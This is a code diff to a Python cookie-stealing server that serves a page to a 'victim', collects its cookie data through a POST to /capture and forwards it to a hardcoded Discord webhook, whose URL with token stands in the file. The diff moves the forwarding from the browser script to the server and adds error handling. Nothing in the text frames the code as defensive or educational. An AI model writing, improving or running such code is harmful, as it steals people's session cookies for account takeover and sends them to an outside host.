@@ -1,30 +1,23 @@
 import http.server
 import socketserver
 import requests
-import json
 import os
 
-# YOUR SPECIFIC WEBHOOK URL IS HERE
+# YOUR DISCORD WEBHOOK
 WEBHOOK_URL = "https://discord.com/api/webhooks/1587197861265932421/yw809O07X5hXecbg_tOONLP3a6_VNBjP5DqhO9ixiqt21QFn4fo7pcRSmyZtnRwPPq8t"
 
-# The HTML page sent to the victim
 HTML_CONTENT = """
 <!DOCTYPE html>
 <html>
 <body>
 <script>
-    // This fetches the cookie by sending a POST request back to our server
+    // Send the cookie to our OWN server (/capture)
     fetch('/capture', {
         method: 'POST',
         credentials: 'include',
         headers: {'Content-Type': 'application/json'}
-    }).then(r => r.text()).then(text => {
-        // Send the captured data to Discord using your webhook
-        fetch("""" + WEBHOOK_URL + """", {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({content: "**Cookie Captured:** `" + text + "`"})
-        });
+    }).then(response => {
+        console.log("Cookie sent to server");
     });
 </script>
 </body>
@@ -40,15 +33,19 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self.wfile.write(HTML_CONTENT.encode())
             
     def do_POST(self):
-        # Read the data sent from the browser
+        # Read the cookie data sent from the browser
         content_length = int(self.headers['Content-Length'])
         post_data = self.rfile.read(content_length)
         
-        # Send that data to your Discord Webhook
+        # Forward that data to Discord
         payload = {
-            "content": f"**Raw Cookie Data:** `{post_data.decode()}`"
+            "content": f"**🍪 Cookie Captured:** `{post_data.decode()}`"
         }
-        requests.post(WEBHOOK_URL, json=payload)
+        try:
+            requests.post(WEBHOOK_URL, json=payload)
+            print("Sent to Discord!")
+        except Exception as e:
+            print(f"Error sending to Discord: {e}")
         
         self.send_response(200)
         self.end_headers()
